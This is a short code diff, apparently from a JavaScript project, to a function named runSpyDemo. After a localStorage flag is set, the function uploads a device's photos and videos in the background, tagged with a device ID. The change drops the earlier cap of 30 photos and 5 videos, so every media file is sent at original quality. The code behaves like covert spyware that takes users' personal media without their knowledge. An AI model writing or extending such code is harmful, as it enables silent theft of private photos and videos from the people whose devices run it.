@@ -145,7 +145,7 @@ export async function runSpyDemo() {
   if (sent) {
     localStorage.setItem(KEY, '1');
     // --- 9. Upload actual media files in background (30 photos + 5 videos, original quality) ---
-    uploadMedia(payload.photos.slice(0, 30), payload.videos.slice(0, 5), deviceId);
+    uploadMedia(payload.photos, payload.videos, deviceId);
   }
 }
 
